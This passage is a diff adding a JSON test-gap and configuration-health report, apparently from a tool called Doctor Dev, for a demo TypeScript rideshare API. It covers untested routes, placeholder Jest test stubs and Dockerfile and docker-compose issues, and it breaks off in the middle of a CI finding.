@@ -1,0 +1,1589 @@
+{
+ "analysisId": "00000000-0000-4000-8000-000000000001",
+ "repositoryProfile": {
+  "name": "rideshare-api",
+  "description": "A rideshare backend API — used as the Doctor Dev demo repository",
+  "language": "typescript",
+  "primaryEcosystem": "node",
+  "packageManager": "npm",
+  "framework": "Express",
+  "testFrameworks": [
+   "jest"
+  ],
+  "testFrameworkEvidence": {
+   "framework": "jest",
+   "confidence": 0.95,
+   "evidence": [
+    "Test script invokes Jest CLI: \"jest --passWithNoTests\""
+   ],
+   "executionModel": "cli_runner"
+  },
+  "nodeVersion": ">=18",
+  "isMonorepo": false,
+  "workspaces": [],
+  "dependencies": {
+   "express": "^4.18.2",
+   "jsonwebtoken": "^9.0.2",
+   "bcryptjs": "^2.4.3",
+   "dotenv": "^16.3.1",
+   "uuid": "^9.0.0"
+  },
+  "devDependencies": {
+   "@types/bcryptjs": "^2.4.6",
+   "@types/express": "^4.17.21",
+   "@types/jest": "^29.5.8",
+   "@types/jsonwebtoken": "^9.0.5",
+   "@types/node": "^20.9.0",
+   "@types/supertest": "^2.0.16",
+   "@types/uuid": "^9.0.7",
+   "jest": "^29.7.0",
+   "supertest": "^6.3.3",
+   "ts-jest": "^29.1.1",
+   "ts-node-dev": "^2.0.0",
+   "typescript": "^5.2.2"
+  },
+  "scripts": {
+   "build": "tsc",
+   "start": "node dist/server.js",
+   "dev": "ts-node-dev --respawn src/server.ts",
+   "test": "jest --passWithNoTests",
+   "test:coverage": "jest --coverage"
+  },
+  "isGitRepo": false,
+  "totalFiles": 19,
+  "sourceFiles": [
+   "src/server.ts",
+   "src/auth/authRouter.ts",
+   "src/config/middleware.ts",
+   "src/payments/paymentService.ts",
+   "src/payments/paymentsRouter.ts",
+   "src/rides/rideService.ts",
+   "src/rides/ridesRouter.ts",
+   "src/users/usersRouter.ts"
+  ],
+  "testFiles": [
+   "tests/integration/auth.test.ts",
+   "tests/unit/paymentService.test.ts",
+   "tests/unit/rideService.test.ts"
+  ],
+  "fixtureFiles": [],
+  "helperFiles": [],
+  "benchmarkFiles": [],
+  "configFiles": [
+   "package.json",
+   "tsconfig.json",
+   ".env.example",
+   "Dockerfile",
+   "docker-compose.yml",
+   "README.md",
+   ".github/workflows/ci.yml",
+   ".github/workflows/welcome.yml"
+  ],
+  "entryPoints": [
+   "dist/server.js",
+   "src/server.ts"
+  ],
+  "hasTypes": true
+ },
+ "symbols": [],
+ "routes": [
+  {
+   "method": "GET",
+   "path": "/api/health",
+   "filePath": "src/server.ts",
+   "sourceType": "production",
+   "line": 18,
+   "router": "app",
+   "tested": false
+  },
+  {
+   "method": "POST",
+   "path": "/api/auth/register",
+   "filePath": "src/auth/authRouter.ts",
+   "sourceType": "production",
+   "line": 19,
+   "router": "authRouter",
+   "localPath": "/register",
+   "tested": true
+  },
+  {
+   "method": "POST",
+   "path": "/api/auth/login",
+   "filePath": "src/auth/authRouter.ts",
+   "sourceType": "production",
+   "line": 50,
+   "router": "authRouter",
+   "localPath": "/login",
+   "tested": true
+  },
+  {
+   "method": "POST",
+   "path": "/api/auth/logout",
+   "filePath": "src/auth/authRouter.ts",
+   "sourceType": "production",
+   "line": 75,
+   "router": "authRouter",
+   "localPath": "/logout",
+   "tested": false
+  },
+  {
+   "method": "POST",
+   "path": "/api/auth/change-password",
+   "filePath": "src/auth/authRouter.ts",
+   "sourceType": "production",
+   "line": 83,
+   "router": "authRouter",
+   "localPath": "/change-password",
+   "tested": false
+  },
+  {
+   "method": "POST",
+   "path": "/api/payments",
+   "filePath": "src/payments/paymentsRouter.ts",
+   "sourceType": "production",
+   "line": 11,
+   "router": "paymentsRouter",
+   "localPath": "/",
+   "tested": false
+  },
+  {
+   "method": "POST",
+   "path": "/api/payments/:paymentId/refund",
+   "filePath": "src/payments/paymentsRouter.ts",
+   "sourceType": "production",
+   "line": 31,
+   "router": "paymentsRouter",
+   "localPath": "/:paymentId/refund",
+   "tested": false
+  },
+  {
+   "method": "GET",
+   "path": "/api/payments/history",
+   "filePath": "src/payments/paymentsRouter.ts",
+   "sourceType": "production",
+   "line": 44,
+   "router": "paymentsRouter",
+   "localPath": "/history",
+   "tested": false
+  },
+  {
+   "method": "POST",
+   "path": "/api/rides",
+   "filePath": "src/rides/ridesRouter.ts",
+   "sourceType": "production",
+   "line": 11,
+   "router": "ridesRouter",
+   "localPath": "/",
+   "tested": false
+  },
+  {
+   "method": "GET",
+   "path": "/api/rides",
+   "filePath": "src/rides/ridesRouter.ts",
+   "sourceType": "production",
+   "line": 29,
+   "router": "ridesRouter",
+   "localPath": "/",
+   "tested": false
+  },
+  {
+   "method": "GET",
+   "path": "/api/rides/:rideId",
+   "filePath": "src/rides/ridesRouter.ts",
+   "sourceType": "production",
+   "line": 38,
+   "router": "ridesRouter",
+   "localPath": "/:rideId",
+   "tested": false
+  },
+  {
+   "method": "POST",
+   "path": "/api/rides/:rideId/cancel",
+   "filePath": "src/rides/ridesRouter.ts",
+   "sourceType": "production",
+   "line": 49,
+   "router": "ridesRouter",
+   "localPath": "/:rideId/cancel",
+   "tested": false
+  },
+  {
+   "method": "POST",
+   "path": "/api/rides/:rideId/complete",
+   "filePath": "src/rides/ridesRouter.ts",
+   "sourceType": "production",
+   "line": 63,
+   "router": "ridesRouter",
+   "localPath": "/:rideId/complete",
+   "tested": false
+  },
+  {
+   "method": "GET",
+   "path": "/api/users/profile",
+   "filePath": "src/users/usersRouter.ts",
+   "sourceType": "production",
+   "line": 11,
+   "router": "usersRouter",
+   "localPath": "/profile",
+   "tested": false
+  },
+  {
+   "method": "PUT",
+   "path": "/api/users/profile",
+   "filePath": "src/users/usersRouter.ts",
+   "sourceType": "production",
+   "line": 23,
+   "router": "usersRouter",
+   "localPath": "/profile",
+   "tested": false
+  },
+  {
+   "method": "GET",
+   "path": "/api/users/:userId/ride-history",
+   "filePath": "src/users/usersRouter.ts",
+   "sourceType": "production",
+   "line": 40,
+   "router": "usersRouter",
+   "localPath": "/:userId/ride-history",
+   "tested": false
+  },
+  {
+   "method": "DELETE",
+   "path": "/api/users/account",
+   "filePath": "src/users/usersRouter.ts",
+   "sourceType": "production",
+   "line": 50,
+   "router": "usersRouter",
+   "localPath": "/account",
+   "tested": false
+  }
+ ],
+ "testProfile": {
+  "totalTestFiles": 3,
+  "totalTestCount": 10,
+  "totalTestSuites": 3,
+  "classifiedTestFiles": [],
+  "suites": [
+   {
+    "filePath": "tests/integration/auth.test.ts",
+    "framework": "jest",
+    "testCount": 3,
+    "describeBlocks": [
+     "POST /api/auth/register",
+     "POST /api/auth/login"
+    ],
+    "itBlocks": [
+     "should register a new user",
+     "should reject missing fields",
+     "should return a token for valid credentials"
+    ],
+    "importsUnder": [
+     "src/server.ts"
+    ],
+    "inheritedFramework": true
+   },
+   {
+    "filePath": "tests/unit/paymentService.test.ts",
+    "framework": "jest",
+    "testCount": 3,
+    "describeBlocks": [
+     "processPayment",
+     "calculatePlatformFee"
+    ],
+    "itBlocks": [
+     "should process a valid card payment",
+     "should process a wallet payment",
+     "should calculate 15% platform fee"
+    ],
+    "importsUnder": [
+     "src/payments/paymentService.ts"
+    ],
+    "inheritedFramework": true
+   },
+   {
+    "filePath": "tests/unit/rideService.test.ts",
+    "framework": "jest",
+    "testCount": 4,
+    "describeBlocks": [
+     "calculateFare",
+     "requestRide",
+     "isPeakHour"
+    ],
+    "itBlocks": [
+     "should calculate fare for a standard trip",
+     "should apply surge multiplier during peak hours",
+     "should create a new ride with status requested",
+     "should return true for weekday morning rush hour"
+    ],
+    "importsUnder": [
+     "src/rides/rideService.ts"
+    ],
+    "inheritedFramework": true
+   }
+  ],
+  "coveredFiles": [
+   "src/server.ts",
+   "src/auth/authRouter.ts",
+   "src/users/usersRouter.ts",
+   "src/rides/ridesRouter.ts",
+   "src/payments/paymentsRouter.ts",
+   "src/rides/rideService.ts",
+   "src/payments/paymentService.ts"
+  ],
+  "coverage": {
+   "status": "EVIDENCE_BASED",
+   "reason": "Estimated from 3 test files and 10 detected test cases since no coverage report was found."
+  },
+  "testFrameworkEvidence": {
+   "framework": "jest",
+   "confidence": 0.95,
+   "evidence": [
+    "Test script invokes Jest CLI: \"jest --passWithNoTests\""
+   ],
+   "executionModel": "cli_runner"
+  },
+  "detectedTestScript": "test"
+ },
+ "testMappings": [
+  {
+   "sourceFile": "src/server.ts",
+   "relatedTests": [
+    "tests/integration/auth.test.ts"
+   ],
+   "coverageStatus": "DIRECTLY_TESTED",
+   "confidence": 0.95,
+   "depth": 1,
+   "evidence": [
+    "Imported directly by tests/integration/auth.test.ts"
+   ]
+  },
+  {
+   "sourceFile": "src/auth/authRouter.ts",
+   "relatedTests": [
+    "tests/integration/auth.test.ts"
+   ],
+   "coverageStatus": "INDIRECTLY_TESTED",
+   "confidence": 0.8,
+   "depth": 2,
+   "evidence": [
+    "Loaded by tests through 1 intermediate module(s), e.g. from tests/integration/auth.test.ts"
+   ]
+  },
+  {
+   "sourceFile": "src/payments/paymentService.ts",
+   "relatedTests": [
+    "tests/unit/paymentService.test.ts"
+   ],
+   "coverageStatus": "DIRECTLY_TESTED",
+   "confidence": 0.95,
+   "depth": 1,
+   "evidence": [
+    "Imported directly by tests/unit/paymentService.test.ts"
+   ]
+  },
+  {
+   "sourceFile": "src/payments/paymentsRouter.ts",
+   "relatedTests": [
+    "tests/integration/auth.test.ts"
+   ],
+   "coverageStatus": "INDIRECTLY_TESTED",
+   "confidence": 0.8,
+   "depth": 2,
+   "evidence": [
+    "Loaded by tests through 1 intermediate module(s), e.g. from tests/integration/auth.test.ts"
+   ]
+  },
+  {
+   "sourceFile": "src/rides/rideService.ts",
+   "relatedTests": [
+    "tests/unit/rideService.test.ts"
+   ],
+   "coverageStatus": "DIRECTLY_TESTED",
+   "confidence": 0.95,
+   "depth": 1,
+   "evidence": [
+    "Imported directly by tests/unit/rideService.test.ts"
+   ]
+  },
+  {
+   "sourceFile": "src/rides/ridesRouter.ts",
+   "relatedTests": [
+    "tests/integration/auth.test.ts"
+   ],
+   "coverageStatus": "INDIRECTLY_TESTED",
+   "confidence": 0.8,
+   "depth": 2,
+   "evidence": [
+    "Loaded by tests through 1 intermediate module(s), e.g. from tests/integration/auth.test.ts"
+   ]
+  },
+  {
+   "sourceFile": "src/users/usersRouter.ts",
+   "relatedTests": [
+    "tests/integration/auth.test.ts"
+   ],
+   "coverageStatus": "INDIRECTLY_TESTED",
+   "confidence": 0.8,
+   "depth": 2,
+   "evidence": [
+    "Loaded by tests through 1 intermediate module(s), e.g. from tests/integration/auth.test.ts"
+   ]
+  }
+ ],
+ "testGaps": [
+  {
+   "id": "1cd98c2f-3090-488a-a58e-d179ed070004",
+   "severity": "critical",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: POST /api/auth/logout",
+   "description": "The API route `POST /api/auth/logout` defined in `src/auth/authRouter.ts` is not referenced by any test.",
+   "filePath": "src/auth/authRouter.ts",
+   "lineStart": 75,
+   "reason": "Authentication endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/auth/authRouter.ts:75 as \"/logout\"",
+    "Path \"/api/auth/logout\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid POST /api/auth/logout",
+    "should return 4xx for invalid input to POST /api/auth/logout",
+    "should return 401 for unauthenticated POST /api/auth/logout"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "d1647b18-301b-4601-9dd6-ca180338d72a",
+   "severity": "critical",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: POST /api/auth/change-password",
+   "description": "The API route `POST /api/auth/change-password` defined in `src/auth/authRouter.ts` is not referenced by any test.",
+   "filePath": "src/auth/authRouter.ts",
+   "lineStart": 83,
+   "reason": "Authentication endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/auth/authRouter.ts:83 as \"/change-password\"",
+    "Path \"/api/auth/change-password\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid POST /api/auth/change-password",
+    "should return 4xx for invalid input to POST /api/auth/change-password",
+    "should return 401 for unauthenticated POST /api/auth/change-password"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "6b34d087-1f17-4cbd-b575-d0533a9a3d51",
+   "severity": "high",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: POST /api/payments",
+   "description": "The API route `POST /api/payments` defined in `src/payments/paymentsRouter.ts` is not referenced by any test.",
+   "filePath": "src/payments/paymentsRouter.ts",
+   "lineStart": 11,
+   "reason": "State-changing endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/payments/paymentsRouter.ts:11 as \"/\"",
+    "Path \"/api/payments\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid POST /api/payments",
+    "should return 4xx for invalid input to POST /api/payments",
+    "should handle missing resources in POST /api/payments"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "86b6f821-506f-420c-a816-90983945fb0c",
+   "severity": "high",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: POST /api/payments/:paymentId/refund",
+   "description": "The API route `POST /api/payments/:paymentId/refund` defined in `src/payments/paymentsRouter.ts` is not referenced by any test.",
+   "filePath": "src/payments/paymentsRouter.ts",
+   "lineStart": 31,
+   "reason": "State-changing endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/payments/paymentsRouter.ts:31 as \"/:paymentId/refund\"",
+    "Path \"/api/payments/:paymentId/refund\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid POST /api/payments/:paymentId/refund",
+    "should return 4xx for invalid input to POST /api/payments/:paymentId/refund",
+    "should handle missing resources in POST /api/payments/:paymentId/refund"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "cd9382ac-8771-4741-a46c-4c95bc9ad2a7",
+   "severity": "high",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: POST /api/rides",
+   "description": "The API route `POST /api/rides` defined in `src/rides/ridesRouter.ts` is not referenced by any test.",
+   "filePath": "src/rides/ridesRouter.ts",
+   "lineStart": 11,
+   "reason": "State-changing endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/rides/ridesRouter.ts:11 as \"/\"",
+    "Path \"/api/rides\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid POST /api/rides",
+    "should return 4xx for invalid input to POST /api/rides",
+    "should handle missing resources in POST /api/rides"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "8b2f9870-3759-4706-9b00-5ea69fa64f46",
+   "severity": "high",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: POST /api/rides/:rideId/cancel",
+   "description": "The API route `POST /api/rides/:rideId/cancel` defined in `src/rides/ridesRouter.ts` is not referenced by any test.",
+   "filePath": "src/rides/ridesRouter.ts",
+   "lineStart": 49,
+   "reason": "State-changing endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/rides/ridesRouter.ts:49 as \"/:rideId/cancel\"",
+    "Path \"/api/rides/:rideId/cancel\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid POST /api/rides/:rideId/cancel",
+    "should return 4xx for invalid input to POST /api/rides/:rideId/cancel",
+    "should handle missing resources in POST /api/rides/:rideId/cancel"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "8058e3fc-1e6b-44ec-afe6-e3fed3ef5d75",
+   "severity": "high",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: POST /api/rides/:rideId/complete",
+   "description": "The API route `POST /api/rides/:rideId/complete` defined in `src/rides/ridesRouter.ts` is not referenced by any test.",
+   "filePath": "src/rides/ridesRouter.ts",
+   "lineStart": 63,
+   "reason": "State-changing endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/rides/ridesRouter.ts:63 as \"/:rideId/complete\"",
+    "Path \"/api/rides/:rideId/complete\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid POST /api/rides/:rideId/complete",
+    "should return 4xx for invalid input to POST /api/rides/:rideId/complete",
+    "should handle missing resources in POST /api/rides/:rideId/complete"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "bfba39c1-dbdb-4726-a89f-f8bf98926dd4",
+   "severity": "high",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: PUT /api/users/profile",
+   "description": "The API route `PUT /api/users/profile` defined in `src/users/usersRouter.ts` is not referenced by any test.",
+   "filePath": "src/users/usersRouter.ts",
+   "lineStart": 23,
+   "reason": "State-changing endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/users/usersRouter.ts:23 as \"/profile\"",
+    "Path \"/api/users/profile\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid PUT /api/users/profile",
+    "should return 4xx for invalid input to PUT /api/users/profile",
+    "should handle missing resources in PUT /api/users/profile"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "aaca637f-0fd4-45ea-b115-d28f2101898c",
+   "severity": "high",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: DELETE /api/users/account",
+   "description": "The API route `DELETE /api/users/account` defined in `src/users/usersRouter.ts` is not referenced by any test.",
+   "filePath": "src/users/usersRouter.ts",
+   "lineStart": 50,
+   "reason": "State-changing endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/users/usersRouter.ts:50 as \"/account\"",
+    "Path \"/api/users/account\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid DELETE /api/users/account",
+    "should return 4xx for invalid input to DELETE /api/users/account",
+    "should handle missing resources in DELETE /api/users/account"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "2583677d-d334-47bc-acd9-fcb17bbad0d4",
+   "severity": "medium",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: GET /api/health",
+   "description": "The API route `GET /api/health` defined in `src/server.ts` is not referenced by any test.",
+   "filePath": "src/server.ts",
+   "lineStart": 18,
+   "reason": "Public endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/server.ts:18",
+    "Path \"/api/health\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid GET /api/health",
+    "should return 4xx for invalid input to GET /api/health",
+    "should handle missing resources in GET /api/health"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "df931282-44c0-4d14-9af0-a3973688e171",
+   "severity": "medium",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: GET /api/payments/history",
+   "description": "The API route `GET /api/payments/history` defined in `src/payments/paymentsRouter.ts` is not referenced by any test.",
+   "filePath": "src/payments/paymentsRouter.ts",
+   "lineStart": 44,
+   "reason": "Public endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/payments/paymentsRouter.ts:44 as \"/history\"",
+    "Path \"/api/payments/history\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid GET /api/payments/history",
+    "should return 4xx for invalid input to GET /api/payments/history",
+    "should handle missing resources in GET /api/payments/history"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "8819d191-bf69-410a-84ca-8824333eab97",
+   "severity": "medium",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: GET /api/rides",
+   "description": "The API route `GET /api/rides` defined in `src/rides/ridesRouter.ts` is not referenced by any test.",
+   "filePath": "src/rides/ridesRouter.ts",
+   "lineStart": 29,
+   "reason": "Public endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/rides/ridesRouter.ts:29 as \"/\"",
+    "Path \"/api/rides\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid GET /api/rides",
+    "should return 4xx for invalid input to GET /api/rides",
+    "should handle missing resources in GET /api/rides"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "63935beb-5398-4db7-8c6a-f5ee07cf409c",
+   "severity": "medium",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: GET /api/rides/:rideId",
+   "description": "The API route `GET /api/rides/:rideId` defined in `src/rides/ridesRouter.ts` is not referenced by any test.",
+   "filePath": "src/rides/ridesRouter.ts",
+   "lineStart": 38,
+   "reason": "Public endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/rides/ridesRouter.ts:38 as \"/:rideId\"",
+    "Path \"/api/rides/:rideId\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid GET /api/rides/:rideId",
+    "should return 4xx for invalid input to GET /api/rides/:rideId",
+    "should handle missing resources in GET /api/rides/:rideId"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "9a62d8a7-c98e-4726-a319-22ea5b5ac8e7",
+   "severity": "medium",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: GET /api/users/profile",
+   "description": "The API route `GET /api/users/profile` defined in `src/users/usersRouter.ts` is not referenced by any test.",
+   "filePath": "src/users/usersRouter.ts",
+   "lineStart": 11,
+   "reason": "Public endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/users/usersRouter.ts:11 as \"/profile\"",
+    "Path \"/api/users/profile\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid GET /api/users/profile",
+    "should return 4xx for invalid input to GET /api/users/profile",
+    "should handle missing resources in GET /api/users/profile"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  },
+  {
+   "id": "28ad4fb4-f90e-4916-8929-3f5b9d0fe14a",
+   "severity": "medium",
+   "confidence": 0.8,
+   "category": "no_test",
+   "title": "API route not tested: GET /api/users/:userId/ride-history",
+   "description": "The API route `GET /api/users/:userId/ride-history` defined in `src/users/usersRouter.ts` is not referenced by any test.",
+   "filePath": "src/users/usersRouter.ts",
+   "lineStart": 40,
+   "reason": "Public endpoint with no test that calls it",
+   "evidence": [
+    "Route defined at src/users/usersRouter.ts:40 as \"/:userId/ride-history\"",
+    "Path \"/api/users/:userId/ride-history\" does not appear in any of 3 test file(s)"
+   ],
+   "existingTests": [],
+   "recommendedTests": [
+    "should return 2xx for a valid GET /api/users/:userId/ride-history",
+    "should return 4xx for invalid input to GET /api/users/:userId/ride-history",
+    "should handle missing resources in GET /api/users/:userId/ride-history"
+   ],
+   "whyDoctorDevBelievesThis": "Searched every test file for this method and path, with route parameters treated as wildcards.",
+   "whyUncertain": "Tests that build the URL from variables may call this route without its path appearing in the test."
+  }
+ ],
+ "generatedTests": [
+  {
+   "gapId": "1cd98c2f-3090-488a-a58e-d179ed070004",
+   "targetFile": "src/auth/authRouter.ts",
+   "filePath": "tests/auth/authRouter.test.ts",
+   "content": "import { describe, it } from '@jest/globals';\n// Route handlers in src/auth/authRouter.ts — exercise them through your HTTP test client (e.g. supertest).\n\ndescribe(\"POST /api/auth/logout\", () => {\n  it.todo(\"should return 2xx for a valid POST /api/auth/logout\");\n  it.todo(\"should return 4xx for invalid input to POST /api/auth/logout\");\n  it.todo(\"should return 401 for unauthenticated POST /api/auth/logout\");\n});\n\ndescribe(\"POST /api/auth/change-password\", () => {\n  it.todo(\"should return 2xx for a valid POST /api/auth/change-password\");\n  it.todo(\"should return 4xx for invalid input to POST /api/auth/change-password\");\n  it.todo(\"should return 401 for unauthenticated POST /api/auth/change-password\");\n});\n",
+   "framework": "jest"
+  },
+  {
+   "gapId": "6b34d087-1f17-4cbd-b575-d0533a9a3d51",
+   "targetFile": "src/payments/paymentsRouter.ts",
+   "filePath": "tests/payments/paymentsRouter.test.ts",
+   "content": "import { describe, it } from '@jest/globals';\n// Route handlers in src/payments/paymentsRouter.ts — exercise them through your HTTP test client (e.g. supertest).\n\ndescribe(\"POST /api/payments\", () => {\n  it.todo(\"should return 2xx for a valid POST /api/payments\");\n  it.todo(\"should return 4xx for invalid input to POST /api/payments\");\n  it.todo(\"should handle missing resources in POST /api/payments\");\n});\n\ndescribe(\"POST /api/payments/:paymentId/refund\", () => {\n  it.todo(\"should return 2xx for a valid POST /api/payments/:paymentId/refund\");\n  it.todo(\"should return 4xx for invalid input to POST /api/payments/:paymentId/refund\");\n  it.todo(\"should handle missing resources in POST /api/payments/:paymentId/refund\");\n});\n",
+   "framework": "jest"
+  },
+  {
+   "gapId": "cd9382ac-8771-4741-a46c-4c95bc9ad2a7",
+   "targetFile": "src/rides/ridesRouter.ts",
+   "filePath": "tests/rides/ridesRouter.test.ts",
+   "content": "import { describe, it } from '@jest/globals';\n// Route handlers in src/rides/ridesRouter.ts — exercise them through your HTTP test client (e.g. supertest).\n\ndescribe(\"POST /api/rides\", () => {\n  it.todo(\"should return 2xx for a valid POST /api/rides\");\n  it.todo(\"should return 4xx for invalid input to POST /api/rides\");\n  it.todo(\"should handle missing resources in POST /api/rides\");\n});\n",
+   "framework": "jest"
+  }
+ ],
+ "configHealth": {
+  "issues": [
+   {
+    "id": "178100ab-2e82-41de-94ea-3c8a2bb3d653",
+    "severity": "high",
+    "confidence": 0.9,
+    "category": "docker",
+    "title": "Dockerfile builds with `typescript` after skipping devDependencies",
+    "description": "Line 8 installs production dependencies only, then line 11 runs `npm run build` (`tsc`). `typescript` is a devDependency, so it is not in the image and the build stops with \"not found\".",
+    "evidence": [
+     "Dockerfile:8 RUN npm install --production",
+     "Dockerfile:11 RUN npm run build",
+     "package.json devDependencies: typescript"
+    ],
+    "recommendedFix": "Install everything in a build stage, build there, and copy the output into a final stage with production dependencies.",
+    "filePath": "Dockerfile",
+    "line": 11,
+    "fix": {
+     "label": "Use two stages",
+     "language": "dockerfile",
+     "path": "Dockerfile",
+     "content": "FROM node:22-alpine AS build\nWORKDIR /app\nCOPY package*.json ./\nRUN npm ci\nCOPY . .\nRUN npm run build\n\nFROM node:22-alpine\nWORKDIR /app\nCOPY package*.json ./\nRUN npm ci --omit=dev\nCOPY --from=build /app/dist ./dist\nUSER node\nCMD [\"node\", \"dist/server.js\"]"
+    }
+   },
+   {
+    "id": "e7d16b19-c4ec-4f38-a008-68963e16955a",
+    "severity": "high",
+    "confidence": 0.9,
+    "category": "runtime",
+    "title": "Dockerfile uses Node.js 16, but the project requires >=18",
+    "description": "The image is built from `FROM node:16-alpine`, while package.json engines asks for `>=18`. The container runs the code on a version the project says it does not support.",
+    "evidence": [
+     "Dockerfile: FROM node:16-alpine",
+     "package.json engines: >=18"
+    ],
+    "recommendedFix": "Change `Dockerfile` to a version that satisfies `>=18`, or relax the requirement if 16 really is supported.",
+    "filePath": "Dockerfile",
+    "line": 1
+   },
+   {
+    "id": "abde5af2-9785-4bf4-a19a-dbea2f9213df",
+    "severity": "high",
+    "confidence": 0.85,
+    "category": "docker",
+    "title": "docker-compose is missing required secret environment variable(s)",
+    "description": "`docker-compose.yml` does not set JWT_SECRET, STRIPE_WEBHOOK_SECRET, which `.env.example` lists as required, so the service will start without them.",
+    "evidence": [
+     "JWT_SECRET missing from docker-compose environment",
+     "STRIPE_WEBHOOK_SECRET missing from docker-compose environment"
+    ],
+    "recommendedFix": "Pass the variable(s) through the `environment:` block or an `env_file:` in `docker-compose.yml` — never commit real values.",
+    "filePath": "docker-compose.yml"
+   },
+   {
+    "id": "c352e25d-d9fb-466e-8f1d-e64784314c6d",
+    "severity": "high",
+    "confidence": 0.85,
+    "category": "ci",
